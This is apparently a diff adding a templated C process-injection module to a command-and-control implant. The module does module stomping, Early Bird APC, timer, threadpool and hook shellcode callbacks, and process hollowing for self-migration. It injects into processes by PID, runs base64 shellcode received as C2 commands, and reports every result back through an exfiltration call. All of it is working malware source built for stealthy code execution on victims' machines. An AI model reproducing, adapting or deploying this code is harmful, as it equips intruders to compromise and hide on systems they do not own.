+    CloseHandle(hWF);
+    (void)pid;
+    return sst == 0 ? 0 : (int)sst;
+}
+{% endif %}
+
+{% if 'module_stomp' in techniques %}
+/*
+ * Module stomping with an export call.
+ *
+ * The payload is written over the .text of a DLL the target already loaded, so
+ * the memory looks like a normal image section. Execution starts at an export
+ * of that DLL, which is a legitimate-looking call target.
+ */
+static int _module_stomp_start(HANDLE hProc, const unsigned char *sc, SIZE_T sc_sz, DWORD pid) {
+    HANDLE snap = CreateToolhelp32Snapshot(TH32CS_SNAPMODULE | TH32CS_SNAPMODULE32, pid);
+    MODULEENTRY32 me;
+    BYTE *base = NULL;
+    char modname[MAX_MODULE_NAME32 + 1] = {0};
+    int i;
+    if (snap == INVALID_HANDLE_VALUE) return -1;
+    me.dwSize = sizeof(me);
+    if (Module32First(snap, &me)) {
+        do {
+            /* Prefer a module that is loaded but rarely used. */
+            if (_stricmp(me.szModule, "xpssupport.dll") == 0) {
+                base = me.modBaseAddr;
+                strncpy(modname, me.szModule, sizeof(modname) - 1);
+                break;
+            }
+            if (!base && (_stricmp(me.szModule, "combase.dll") == 0 ||
+                          _stricmp(me.szModule, "msvcrt.dll") == 0)) {
+                base = me.modBaseAddr;
+                strncpy(modname, me.szModule, sizeof(modname) - 1);
+            }
+        } while (Module32Next(snap, &me));
+    }
+    CloseHandle(snap);
+    if (!base) return -2;
+
+    IMAGE_DOS_HEADER dos;
+    IMAGE_NT_HEADERS nt;
+    IMAGE_SECTION_HEADER sec;
+    DWORD text_rva = 0, text_sz = 0, exp_rva = 0, exp_sz = 0, fn_rva = 0;
+    if (!ReadProcessMemory(hProc, base, &dos, sizeof(dos), NULL)) return -3;
+    if (dos.e_magic != IMAGE_DOS_SIGNATURE) return -3;
+    if (!ReadProcessMemory(hProc, base + dos.e_lfanew, &nt, sizeof(nt), NULL)) return -3;
+    if (nt.Signature != IMAGE_NT_SIGNATURE) return -3;
+
+    for (i = 0; i < (int)nt.FileHeader.NumberOfSections; i++) {
+        BYTE *sh = base + dos.e_lfanew + sizeof(DWORD) + sizeof(IMAGE_FILE_HEADER) +
+                   nt.FileHeader.SizeOfOptionalHeader + i * sizeof(IMAGE_SECTION_HEADER);
+        if (!ReadProcessMemory(hProc, sh, &sec, sizeof(sec), NULL)) break;
+        if (memcmp(sec.Name, ".text", 5) == 0) {
+            text_rva = sec.VirtualAddress;
+            text_sz  = sec.Misc.VirtualSize;
+            break;
+        }
+    }
+    if (!text_rva || text_sz < sc_sz) return -4;
+
+    exp_rva = nt.OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_EXPORT].VirtualAddress;
+    exp_sz  = nt.OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_EXPORT].Size;
+    if (exp_rva && exp_sz) {
+        IMAGE_EXPORT_DIRECTORY ed;
+        if (ReadProcessMemory(hProc, base + exp_rva, &ed, sizeof(ed), NULL) &&
+            ed.NumberOfFunctions > 0 && ed.NumberOfNames > 0) {
+            DWORD *names = (DWORD *)malloc(ed.NumberOfNames * sizeof(DWORD));
+            WORD  *ords  = (WORD  *)malloc(ed.NumberOfNames * sizeof(WORD));
+            DWORD *funcs = (DWORD *)malloc(ed.NumberOfFunctions * sizeof(DWORD));
+            if (names && ords && funcs &&
+                ReadProcessMemory(hProc, base + ed.AddressOfNames, names,
+                                  ed.NumberOfNames * sizeof(DWORD), NULL) &&
+                ReadProcessMemory(hProc, base + ed.AddressOfNameOrdinals, ords,
+                                  ed.NumberOfNames * sizeof(WORD), NULL) &&
+                ReadProcessMemory(hProc, base + ed.AddressOfFunctions, funcs,
+                                  ed.NumberOfFunctions * sizeof(DWORD), NULL)) {
+                DWORD k;
+                for (k = 0; k < ed.NumberOfNames; k++) {
+                    char nm[64];
+                    if (!ReadProcessMemory(hProc, base + names[k], nm, sizeof(nm) - 1, NULL)) continue;
+                    nm[sizeof(nm) - 1] = '\0';
+                    if (strcmp(nm, "DllGetClassObject") == 0 || strcmp(nm, "DllMain") == 0) {
+                        if (ords[k] < ed.NumberOfFunctions) fn_rva = funcs[ords[k]];
+                        break;
+                    }
+                }
+                if (!fn_rva) fn_rva = funcs[0];
+            }
+            free(names); free(ords); free(funcs);
+        }
+    }
+    if (!fn_rva) return -5;
+    /* The stub must sit where the thread starts, so it goes over the export. */
+    if (fn_rva < text_rva || fn_rva + (DWORD)sc_sz > text_rva + text_sz) return -6;
+
+    DWORD old = 0;
+    SIZE_T written = 0;
+    if (!VirtualProtectEx(hProc, base + text_rva, text_sz, PAGE_EXECUTE_READWRITE, &old))
+        return -7;
+    if (!WriteProcessMemory(hProc, base + fn_rva, sc, sc_sz, &written)) return -8;
+
+    {
+        HANDLE ht = CreateRemoteThread(hProc, NULL, 0,
+                                       (LPTHREAD_START_ROUTINE)(base + fn_rva), NULL, 0, NULL);
+        if (!ht) return -9;
+        WaitForSingleObject(ht, 5000);
+        CloseHandle(ht);
+    }
+    (void)modname;
+    return 0;
+}
+{% endif %}
+
+/* ── dispatch: pick thread-starter by name ── */
+static int _do_remote_start(const char *tech, HANDLE hProc, LPVOID ep, DWORD pid) {
+    if (!tech || !tech[0]) goto _fallback;
+{% if 'classic' in techniques or 'hollow' in techniques %}
+    if (strcmp(tech, "classic") == 0 || strcmp(tech, "hollow") == 0)
+        return _start_classic(hProc, ep, pid);
+{% endif %}
+{% if 'ntcreatethread' in techniques %}
+    if (strcmp(tech, "ntcreatethread") == 0) return _start_ntcreatethread(hProc, ep, pid);
+{% endif %}
+{% if 'apc_queue' in techniques %}
+    if (strcmp(tech, "apc_queue") == 0) return _start_apc(hProc, ep, pid);
+{% endif %}
+{% if 'thread_hijack' in techniques %}
+    if (strcmp(tech, "thread_hijack") == 0) return _start_hijack(hProc, ep, pid);
+{% endif %}
+{% if 'callback' in techniques %}
+    if (strcmp(tech, "callback") == 0) return _start_callback(hProc, ep, pid);
+{% endif %}
+{% if 'special_apc' in techniques %}
+    if (strcmp(tech, "special_apc") == 0) return _start_special_apc(hProc, ep, pid);
+{% endif %}
+{% if 'poolparty' in techniques %}
+    if (strcmp(tech, "poolparty") == 0) return _start_poolparty(hProc, ep, pid);
+{% endif %}
+_fallback:
+{% if 'classic' in techniques %}
+    return _start_classic(hProc, ep, pid);
+{% elif 'ntcreatethread' in techniques %}
+    return _start_ntcreatethread(hProc, ep, pid);
+{% elif 'apc_queue' in techniques %}
+    return _start_apc(hProc, ep, pid);
+{% elif 'thread_hijack' in techniques %}
+    return _start_hijack(hProc, ep, pid);
+{% elif 'callback' in techniques %}
+    return _start_callback(hProc, ep, pid);
+{% elif 'special_apc' in techniques %}
+    return _start_special_apc(hProc, ep, pid);
+{% else %}
+    (void)hProc; (void)ep; (void)pid; return -1;
+{% endif %}
+}
+
+
+/* ── local shellcode execution (in-process; for non-remote techniques) ── */
+
+{% if 'early_bird' in techniques %}
+typedef NTSTATUS (NTAPI *_pNtQApc_t)(HANDLE, PVOID, PVOID, PVOID, PVOID);
+static int _local_early_bird(const unsigned char *sc, size_t sc_sz) {
+    STARTUPINFOA si; PROCESS_INFORMATION pi;
+    ZeroMemory(&si, sizeof(si)); si.cb = sizeof(si);
+    ZeroMemory(&pi, sizeof(pi));
+    char spawn[MAX_PATH], sysdir[MAX_PATH];
+    GetSystemDirectoryA(sysdir, MAX_PATH);
+    snprintf(spawn, MAX_PATH, "%s\\{{ mod.spawn_process | default('svchost.exe') }}", sysdir);
+    if (!CreateProcessA(NULL, spawn, NULL, NULL, FALSE,
+                        CREATE_SUSPENDED | CREATE_NO_WINDOW, NULL, NULL, &si, &pi))
+        return -1;
+    LPVOID remote = VirtualAllocEx(pi.hProcess, NULL, sc_sz,
+                                   MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+    if (!remote) { TerminateProcess(pi.hProcess, 0); CloseHandle(pi.hProcess); CloseHandle(pi.hThread); return -1; }
+    SIZE_T written;
+    WriteProcessMemory(pi.hProcess, remote, sc, sc_sz, &written);
+    DWORD old; VirtualProtectEx(pi.hProcess, remote, sc_sz, PAGE_EXECUTE_READ, &old);
+    _pNtQApc_t NtQApc = (_pNtQApc_t)GetProcAddress(GetModuleHandleA("ntdll.dll"), "NtQueueApcThread");
+    if (!NtQApc) QueueUserAPC((PAPCFUNC)remote, pi.hThread, 0);
+    else NtQApc(pi.hThread, remote, NULL, NULL, NULL);
+    ResumeThread(pi.hThread);
+    CloseHandle(pi.hProcess); CloseHandle(pi.hThread);
+    return 0;
+}
+{% endif %}
+
+{% if 'callback_timer' in techniques %}
+static int _local_timer(const unsigned char *sc, size_t sc_sz) {
+    LPVOID mem = VirtualAlloc(NULL, sc_sz, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+    if (!mem) return -1;
+    memcpy(mem, sc, sc_sz);
+    DWORD old; VirtualProtect(mem, sc_sz, PAGE_EXECUTE_READ, &old);
+    HANDLE hTimer = NULL;
+    HANDLE hEvent = CreateEventA(NULL, FALSE, FALSE, NULL);
+    if (!hEvent) { VirtualFree(mem, 0, MEM_RELEASE); return -1; }
+    if (!CreateTimerQueueTimer(&hTimer, NULL, (WAITORTIMERCALLBACK)mem, NULL, 0, 0, WT_EXECUTEINTIMERTHREAD)) {
+        CloseHandle(hEvent); VirtualFree(mem, 0, MEM_RELEASE); return -1;
+    }
+    WaitForSingleObject(hEvent, 5000);
+    DeleteTimerQueueTimer(NULL, hTimer, NULL);
+    CloseHandle(hEvent);
+    return 0;
+}
+{% endif %}
+
+{% if 'callback_threadpool' in techniques %}
+typedef NTSTATUS (NTAPI *_pTpAlloc_t)(PVOID *, PVOID, PVOID, PVOID);
+typedef VOID     (NTAPI *_pTpPost_t)(PVOID);
+typedef VOID     (NTAPI *_pTpRel_t)(PVOID);
+static int _local_threadpool(const unsigned char *sc, size_t sc_sz) {
+    LPVOID mem = VirtualAlloc(NULL, sc_sz, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+    if (!mem) return -1;
+    memcpy(mem, sc, sc_sz);
+    DWORD old; VirtualProtect(mem, sc_sz, PAGE_EXECUTE_READ, &old);
+    HMODULE ntdll = GetModuleHandleA("ntdll.dll");
+    _pTpAlloc_t TpAlloc = (_pTpAlloc_t)GetProcAddress(ntdll, "TpAllocWork");
+    _pTpPost_t  TpPost  = (_pTpPost_t) GetProcAddress(ntdll, "TpPostWork");
+    _pTpRel_t   TpRel   = (_pTpRel_t)  GetProcAddress(ntdll, "TpReleaseWork");
+    if (!TpAlloc || !TpPost || !TpRel) { VirtualFree(mem, 0, MEM_RELEASE); return -1; }
+    PVOID work = NULL;
+    if (TpAlloc(&work, mem, NULL, NULL) != 0 || !work) { VirtualFree(mem, 0, MEM_RELEASE); return -1; }
+    TpPost(work); Sleep(2000); TpRel(work);
+    return 0;
+}
+{% endif %}
+
+{% if 'callback_hook' in techniques %}
+static HHOOK _g_hook = NULL;
+static LPVOID _g_hook_sc = NULL;
+static LRESULT CALLBACK _hook_proc(int nCode, WPARAM wParam, LPARAM lParam) {
+    if (_g_hook_sc) { typedef void (*sc_fn)(void); ((sc_fn)_g_hook_sc)(); _g_hook_sc = NULL; }
+    return CallNextHookEx(_g_hook, nCode, wParam, lParam);
+}
+static int _local_hook(const unsigned char *sc, size_t sc_sz) {
+    LPVOID mem = VirtualAlloc(NULL, sc_sz, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+    if (!mem) return -1;
+    memcpy(mem, sc, sc_sz);
+    DWORD old; VirtualProtect(mem, sc_sz, PAGE_EXECUTE_READ, &old);
+    _g_hook_sc = mem;
+    _g_hook = SetWindowsHookExA(WH_KEYBOARD_LL, _hook_proc, GetModuleHandle(NULL), 0);
+    if (!_g_hook) { _g_hook_sc = NULL; VirtualFree(mem, 0, MEM_RELEASE); return -1; }
+    MSG msg; DWORD start = GetTickCount();
+    while (GetTickCount() - start < 5000) {
+        if (PeekMessageA(&msg, NULL, 0, 0, PM_REMOVE)) { TranslateMessage(&msg); DispatchMessageA(&msg); }
+        if (!_g_hook_sc) break;
+        Sleep(10);
+    }
+    UnhookWindowsHookEx(_g_hook); _g_hook = NULL;
+    return 0;
+}
+{% endif %}
+
+/* dispatch local SC injection */
+static int _inject_sc_local(const char *tech, const unsigned char *sc, size_t sc_sz) {
+{% if 'early_bird' in techniques %}
+    if (tech && strcmp(tech, "early_bird") == 0) return _local_early_bird(sc, sc_sz);
+{% endif %}
+{% if 'callback_timer' in techniques %}
+    if (tech && strcmp(tech, "callback_timer") == 0) return _local_timer(sc, sc_sz);
+{% endif %}
+{% if 'callback_threadpool' in techniques %}
+    if (tech && strcmp(tech, "callback_threadpool") == 0) return _local_threadpool(sc, sc_sz);
+{% endif %}
+{% if 'callback_hook' in techniques %}
+    if (tech && strcmp(tech, "callback_hook") == 0) return _local_hook(sc, sc_sz);
+{% endif %}
+    /* remote SC injection — find by target_process name */
+    DWORD pid = find_process("{{ mod.target_process | default('explorer.exe') }}");
+    if (!pid) return -1;
+    HANDLE hProc = OpenProcess(PROCESS_ALL_ACCESS, FALSE, pid);
+    if (!hProc) return -1;
+    LPVOID remote = write_remote(hProc, sc, sc_sz);
+    if (!remote) { CloseHandle(hProc); return -1; }
+    int r = _do_remote_start(tech, hProc, remote, pid);
+    CloseHandle(hProc);
+    return r;
+}
+
+
+/* ═══════════════════════════════════════════════════════════════
+   Runtime: inject own PE into an already-running process by PID
+   Called by: proc:inject:{pid}:{technique}
+   ═══════════════════════════════════════════════════════════════ */
+void mod_process_inject_inject_pid(DWORD pid, const char *tech) {
+    HANDLE hProc = OpenProcess(PROCESS_ALL_ACCESS, FALSE, pid);
+    if (!hProc) {
+        char err[80];
+        snprintf(err, sizeof(err), "{\"ok\":false,\"pid\":%lu,\"err\":\"open_process\"}", (unsigned long)pid);
+        c2_exfil("PROCINJECT", err, (int)strlen(err));
+        return;
+    }
+
+    DWORD pe_sz = 0;
+    unsigned char *pe = _read_own_pe(&pe_sz);
+    if (!pe || pe_sz < sizeof(IMAGE_DOS_HEADER)) {
+        CloseHandle(hProc);
+        c2_exfil("PROCINJECT", "{\"ok\":false,\"err\":\"pe_read\"}", 28);
+        return;
+    }
+
+    IMAGE_DOS_HEADER *dos = (IMAGE_DOS_HEADER *)pe;
+    if (dos->e_magic != IMAGE_DOS_SIGNATURE) { free(pe); CloseHandle(hProc); return; }
+    IMAGE_NT_HEADERS *nt = (IMAGE_NT_HEADERS *)(pe + dos->e_lfanew);
+    if (nt->Signature != IMAGE_NT_SIGNATURE) { free(pe); CloseHandle(hProc); return; }
+
+    LPVOID remote_base = _write_pe_to_process(hProc, pe, pe_sz, nt);
+    if (!remote_base) {
+        free(pe); CloseHandle(hProc);
+        c2_exfil("PROCINJECT", "{\"ok\":false,\"err\":\"alloc\"}", 25);
+        return;
+    }
+
+    ULONG_PTR ep = (ULONG_PTR)remote_base + nt->OptionalHeader.AddressOfEntryPoint;
+
+#ifdef _WIN64
+    /* sub rsp,0x28 / mov rax,ep / call rax / add rsp,0x28 / ret */
+    unsigned char stub[21] = {
+        0x48,0x83,0xEC,0x28, 0x48,0xB8,0,0,0,0,0,0,0,0, 0xFF,0xD0, 0x48,0x83,0xC4,0x28, 0xC3
+    };
+    memcpy(stub + 6, &ep, sizeof(ep));
+#else
+    unsigned char stub[7] = { 0xB8,0,0,0,0, 0xFF,0xD0 };
+    DWORD ep32 = (DWORD)ep;
+    memcpy(stub + 1, &ep32, sizeof(ep32));
+#endif
+
+    LPVOID remote_stub = NULL;
+    int ok = -1;
+{% if 'section_map' in techniques %}
+    if (tech && strcmp(tech, "section_map") == 0) {
+        _mark_migrated();
+        ok = _section_map_start(hProc, stub, sizeof(stub), pid);
+    } else
+{% endif %}
+{% if 'module_stomp' in techniques %}
+    if (tech && strcmp(tech, "module_stomp") == 0) {
+        _mark_migrated();
+        ok = _module_stomp_start(hProc, stub, sizeof(stub), pid);
+    } else
+{% endif %}
+    {
+        remote_stub = VirtualAllocEx(hProc, NULL, sizeof(stub),
+                                     MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
+        if (remote_stub) {
+            SIZE_T written;
+            WriteProcessMemory(hProc, remote_stub, stub, sizeof(stub), &written);
+            _mark_migrated();
+            ok = _do_remote_start(tech, hProc, remote_stub, pid);
+        }
+    }
+
+    free(pe);
+    CloseHandle(hProc);
+
+    char resp[160];
+    if (ok == 0)
+        snprintf(resp, sizeof(resp), "{\"ok\":true,\"pid\":%lu,\"tech\":\"%s\"}",
+                 (unsigned long)pid, tech ? tech : "auto");
+    else
+        snprintf(resp, sizeof(resp), "{\"ok\":false,\"pid\":%lu,\"tech\":\"%s\",\"stage\":%d}",
+                 (unsigned long)pid, tech ? tech : "auto", ok);
+    c2_exfil("PROCINJECT", resp, (int)strlen(resp));
+}
+
+
+/* ═══════════════════════════════════════════════════════════════
+   Startup migration: spawn + hollow into spawn_process
+   (existing _migrate_hollow + _spawn_and_hollow logic)
+   ═══════════════════════════════════════════════════════════════ */
+
+static void _migrate_hollow(void) {
+    if (_already_migrated()) return;
+
+    DWORD pe_sz = 0;
+    unsigned char *pe = _read_own_pe(&pe_sz);
+    if (!pe || pe_sz < sizeof(IMAGE_DOS_HEADER)) return;
+
+    IMAGE_DOS_HEADER *dos = (IMAGE_DOS_HEADER *)pe;
+    if (dos->e_magic != IMAGE_DOS_SIGNATURE) { free(pe); return; }
+    IMAGE_NT_HEADERS *nt = (IMAGE_NT_HEADERS *)(pe + dos->e_lfanew);
+    if (nt->Signature != IMAGE_NT_SIGNATURE) { free(pe); return; }
+
+    STARTUPINFOA si; PROCESS_INFORMATION pi;
+    ZeroMemory(&si, sizeof(si)); si.cb = sizeof(si);
+    si.dwFlags = STARTF_USESHOWWINDOW; si.wShowWindow = SW_HIDE;
+    ZeroMemory(&pi, sizeof(pi));
+
+    char spawn[] = "{{ mod.spawn_process | default('notepad.exe') }}";
+    if (!CreateProcessA(NULL, spawn, NULL, NULL, FALSE,
+                        CREATE_NO_WINDOW, NULL, NULL, &si, &pi)) {
+        free(pe); return;
+    }
+
+    WaitForInputIdle(pi.hProcess, 3000);
+
+    LPVOID remote_base = _write_pe_to_process(pi.hProcess, pe, pe_sz, nt);
+    if (!remote_base) {
+        TerminateProcess(pi.hProcess, 0);
+        CloseHandle(pi.hProcess); CloseHandle(pi.hThread);
+        free(pe); return;
+    }
+
+    ULONG_PTR our_ep = (ULONG_PTR)remote_base + nt->OptionalHeader.AddressOfEntryPoint;
+#ifdef _WIN64
+    unsigned char stub[21] = {
+        0x48,0x83,0xEC,0x28, 0x48,0xB8,0,0,0,0,0,0,0,0, 0xFF,0xD0, 0x48,0x83,0xC4,0x28, 0xC3
+    };
+    memcpy(stub + 6, &our_ep, sizeof(our_ep));
+#else
+    unsigned char stub[7] = { 0xB8,0,0,0,0, 0xFF,0xD0 };
+    DWORD ep32 = (DWORD)our_ep;
+    memcpy(stub + 1, &ep32, sizeof(ep32));
+#endif
+
+    LPVOID remote_stub = VirtualAllocEx(pi.hProcess, NULL, sizeof(stub),
+                                         MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
+    if (!remote_stub) {
+        TerminateProcess(pi.hProcess, 0);
+        CloseHandle(pi.hProcess); CloseHandle(pi.hThread);
+        free(pe); return;
+    }
+    SIZE_T written;
+    WriteProcessMemory(pi.hProcess, remote_stub, stub, sizeof(stub), &written);
+    _mark_migrated();
+    HANDLE dup;
+    DuplicateHandle(GetCurrentProcess(), _g_migrate_mutex,
+                    pi.hProcess, &dup, 0, FALSE, DUPLICATE_SAME_ACCESS);
+
+    HANDLE ht = CreateRemoteThread(pi.hProcess, NULL, 0,
+                                    (LPTHREAD_START_ROUTINE)remote_stub, NULL, 0, NULL);
+    if (!ht) {
+        TerminateProcess(pi.hProcess, 0);
+        CloseHandle(pi.hProcess); CloseHandle(pi.hThread);
+        free(pe); return;
+    }
+    CloseHandle(ht);
+    CloseHandle(pi.hProcess); CloseHandle(pi.hThread);
+    free(pe);
+    Sleep(500);
+    ExitProcess(0);
+}
+
+static void _spawn_and_hollow(void) {
+    DWORD pe_sz = 0;
+    unsigned char *pe = _read_own_pe(&pe_sz);
+    int from_mem = 0;
+    if (!pe || pe_sz < sizeof(IMAGE_DOS_HEADER)) {
+        pe = _read_own_pe_mem(&pe_sz);
+        from_mem = 1;
+    }
+    if (!pe || pe_sz < sizeof(IMAGE_DOS_HEADER)) {
+        c2_exfil("DEBUG", "[!] process_inject: failed to read own PE\n", 44);
+        return;
+    }
+
+    IMAGE_DOS_HEADER *dos = (IMAGE_DOS_HEADER *)pe;
+    if (dos->e_magic != IMAGE_DOS_SIGNATURE) { free(pe); return; }
+    IMAGE_NT_HEADERS *nt = (IMAGE_NT_HEADERS *)(pe + dos->e_lfanew);
+    if (nt->Signature != IMAGE_NT_SIGNATURE) { free(pe); return; }
+
+    STARTUPINFOA si; PROCESS_INFORMATION pi;
+    ZeroMemory(&si, sizeof(si)); si.cb = sizeof(si);
+    ZeroMemory(&pi, sizeof(pi));
+
+    const char *arg = c2_cmd_get_arg();
+    char spawn[MAX_PATH];
+    if (arg && arg[0] && !strchr(arg, ':')) {
+        strncpy(spawn, arg, MAX_PATH - 1);
+        spawn[MAX_PATH - 1] = '\0';
+    } else {
+        char sysdir[MAX_PATH];
+        GetSystemDirectoryA(sysdir, MAX_PATH);
+        snprintf(spawn, MAX_PATH, "%s\\{{ mod.spawn_process | default('notepad.exe') }}", sysdir);
+    }
+
+    if (!CreateProcessA(NULL, spawn, NULL, NULL, FALSE,
+                        CREATE_SUSPENDED | CREATE_NO_WINDOW, NULL, NULL, &si, &pi)) {
+        char msg[128];
+        snprintf(msg, sizeof(msg), "[!] process_inject: CreateProcess failed (%lu)\n", GetLastError());
+        c2_exfil("DEBUG", msg, (int)strlen(msg));
+        free(pe); return;
+    }
+
+    CONTEXT ctx; ctx.ContextFlags = CONTEXT_FULL;
+    GetThreadContext(pi.hThread, &ctx);
+
+#ifdef _WIN64
+    ULONGLONG peb_imgbase = ctx.Rdx + 0x10;
+    ULONGLONG orig_base;
+    ReadProcessMemory(pi.hProcess, (PVOID)peb_imgbase, &orig_base, sizeof(orig_base), NULL);
+#else
+    DWORD peb_imgbase = ctx.Ebx + 0x08;
+    DWORD orig_base;
+    ReadProcessMemory(pi.hProcess, (PVOID)peb_imgbase, &orig_base, sizeof(orig_base), NULL);
+#endif
+
+    typedef NTSTATUS(WINAPI *pNtUnmap)(HANDLE, PVOID);
+    pNtUnmap NtUnmap = (pNtUnmap)GetProcAddress(GetModuleHandleA("ntdll.dll"), "NtUnmapViewOfSection");
+    if (NtUnmap) NtUnmap(pi.hProcess, (PVOID)(ULONG_PTR)orig_base);
+
+    ULONG_PTR preferred = from_mem ? (ULONG_PTR)GetModuleHandle(NULL) : nt->OptionalHeader.ImageBase;
+    LPVOID remote_base = VirtualAllocEx(pi.hProcess, (PVOID)preferred,
+        nt->OptionalHeader.SizeOfImage, MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
+    if (!remote_base)
+        remote_base = VirtualAllocEx(pi.hProcess, NULL,
+            nt->OptionalHeader.SizeOfImage, MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
+    if (!remote_base) {
+        c2_exfil("DEBUG", "[!] process_inject: VirtualAllocEx failed\n", 44);
+        TerminateProcess(pi.hProcess, 0);
+        CloseHandle(pi.hProcess); CloseHandle(pi.hThread);
+        free(pe); return;
+    }
+
+    SIZE_T written;
+    WriteProcessMemory(pi.hProcess, remote_base, pe, nt->OptionalHeader.SizeOfHeaders, &written);
+    IMAGE_SECTION_HEADER *sec = IMAGE_FIRST_SECTION(nt);
+    for (WORD i = 0; i < nt->FileHeader.NumberOfSections; i++) {
+        DWORD src_off = from_mem ? sec[i].VirtualAddress : sec[i].PointerToRawData;
+        DWORD src_sz  = from_mem ? sec[i].Misc.VirtualSize : sec[i].SizeOfRawData;
+        if (src_sz == 0 || src_off + src_sz > pe_sz) continue;
+        WriteProcessMemory(pi.hProcess,
+            (LPVOID)((ULONG_PTR)remote_base + sec[i].VirtualAddress),
+            pe + src_off, src_sz, &written);
+    }
+
+    if ((ULONG_PTR)remote_base != preferred) {
+        ULONG_PTR delta = (ULONG_PTR)remote_base - preferred;
+        DWORD reloc_rva = nt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_BASERELOC].VirtualAddress;
+        DWORD reloc_sz  = nt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_BASERELOC].Size;
+        if (reloc_rva && reloc_sz) {
+            unsigned char *reloc_buf = (unsigned char *)malloc(reloc_sz);
+            if (reloc_buf) {
+                ReadProcessMemory(pi.hProcess,
+                    (LPVOID)((ULONG_PTR)remote_base + reloc_rva), reloc_buf, reloc_sz, NULL);
+                DWORD offset = 0;
+                while (offset < reloc_sz) {
+                    IMAGE_BASE_RELOCATION *block = (IMAGE_BASE_RELOCATION *)(reloc_buf + offset);
+                    if (block->SizeOfBlock == 0) break;
+                    DWORD entries = (block->SizeOfBlock - sizeof(IMAGE_BASE_RELOCATION)) / sizeof(WORD);
+                    WORD *entry = (WORD *)((unsigned char *)block + sizeof(IMAGE_BASE_RELOCATION));
+                    for (DWORD e = 0; e < entries; e++) {
+                        WORD type = entry[e] >> 12; WORD off = entry[e] & 0xFFF;
+                        if (type == 0) continue;
+                        ULONG_PTR pa = (ULONG_PTR)remote_base + block->VirtualAddress + off;
+#ifdef _WIN64
+                        if (type == IMAGE_REL_BASED_DIR64) {
+                            ULONGLONG val;
+                            ReadProcessMemory(pi.hProcess, (PVOID)pa, &val, sizeof(val), NULL);
+                            val += delta;
+                            WriteProcessMemory(pi.hProcess, (PVOID)pa, &val, sizeof(val), &written);
+                        }
+#else
+                        if (type == IMAGE_REL_BASED_HIGHLOW) {
+                            DWORD val;
+                            ReadProcessMemory(pi.hProcess, (PVOID)pa, &val, sizeof(val), NULL);
+                            val += (DWORD)delta;
+                            WriteProcessMemory(pi.hProcess, (PVOID)pa, &val, sizeof(val), &written);
+                        }
+#endif
+                    }
+                    offset += block->SizeOfBlock;
+                }
+                free(reloc_buf);
+            }
+        }
+    }
+
+    _load_imports_remote(pi.hProcess, pe, nt);
+    if (!from_mem) _fixup_iat(pi.hProcess, pe, nt, remote_base);
+    WriteProcessMemory(pi.hProcess, (PVOID)peb_imgbase, &remote_base, sizeof(remote_base), &written);
+
+#ifdef _WIN64
+    ctx.Rip = (DWORD64)((ULONG_PTR)remote_base + nt->OptionalHeader.AddressOfEntryPoint);
+#else
+    ctx.Eip = (DWORD)((ULONG_PTR)remote_base + nt->OptionalHeader.AddressOfEntryPoint);
+#endif
+    SetThreadContext(pi.hThread, &ctx);
+    ResumeThread(pi.hThread);
+    CloseHandle(pi.hProcess); CloseHandle(pi.hThread);
+    free(pe);
+
+    char msg[128];
+    int n = snprintf(msg, sizeof(msg), "[+] Spawned %s (PID %lu) and injected\n", spawn, pi.dwProcessId);
+    c2_exfil("DEBUG", msg, n);
+}
+
+
+/* ═══════════════════════════════════════════════════════════════
+   Public API
+   ═══════════════════════════════════════════════════════════════ */
+
+void mod_process_inject_migrate(void) {
+{% if mod.inject_on_startup %}
+    if (_already_migrated()) return;
+    {% set st = mod.startup_technique | default('hollow') %}
+    {% if st == 'hollow' %}
+    _migrate_hollow();
+    {% elif st == 'early_bird' %}
+    {% if 'early_bird' in techniques %}
+    unsigned char dummy[1] = {0};
+    _local_early_bird(dummy, 0);
+    {% else %}
+    _migrate_hollow();
+    {% endif %}
+    {% else %}
+    /* inject self into a running instance of target_process */
+    DWORD pid = find_process("{{ mod.target_process | default('explorer.exe') }}");
+    if (pid > 0) mod_process_inject_inject_pid(pid, "{{ st }}");
+    {% endif %}
+{% endif %}
+}
+
+void mod_process_inject_trigger(const char *host, int port) {
+    (void)host; (void)port;
+    const char *arg = c2_cmd_get_arg();
+    if (!arg) arg = "";
+
+#ifdef _WIN32
+    /* ── NEW: {pid}:{technique} format ── */
+    if (arg[0] >= '1' && arg[0] <= '9') {
+        char *endp;
+        unsigned long pid = strtoul(arg, &endp, 10);
+        if (pid > 0 && endp != arg && *endp == ':') {
+            mod_process_inject_inject_pid((DWORD)pid, endp + 1);
+            return;
+        }
+    }
+
+    /* ── Legacy: empty or process name → hollow ── */
+    if (!arg[0] || strchr(arg, '.') != NULL || strchr(arg, '\\') != NULL) {
+        _spawn_and_hollow();
+        return;
+    }
+
+    /* ── Legacy: base64 shellcode → inject via default technique ── */
+    size_t sc_sz = 0;
+    unsigned char *sc = b64_decode(arg, &sc_sz);
+    if (!sc || sc_sz == 0) return;
+    _inject_sc_local(NULL, sc, sc_sz);
+    memset(sc, 0, sc_sz);
+    free(sc);
+#else
+    /* Linux: {pid}:{tech} */
+    if (arg[0] >= '1' && arg[0] <= '9') {
+        char *endp;
+        unsigned long pid = strtoul(arg, &endp, 10);
+        (void)pid; (void)endp;
+        /* Linux PID inject handled via ptrace in mod_sysinfo_proc */
+    }
+    if (!arg || !arg[0]) return;
+    /* Linux legacy shellcode */
+    size_t sc_sz = 0;
+    unsigned char *sc = b64_decode(arg, &sc_sz);
+    if (!sc || sc_sz == 0) return;
+    void *mem = mmap(NULL, sc_sz, PROT_READ | PROT_WRITE, MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+    if (mem != MAP_FAILED) {
+        memcpy(mem, sc, sc_sz);
+        mprotect(mem, sc_sz, PROT_READ | PROT_EXEC);
+        if (fork() == 0) { ((void(*)(void))mem)(); _exit(0); }
+        munmap(mem, sc_sz);
+    }
+    memset(sc, 0, sc_sz);
+    free(sc);
+#endif
+}
+
+int mod_process_inject_tick(const char *host, int port) {
+    (void)host; (void)port;
+    return 0;
+}
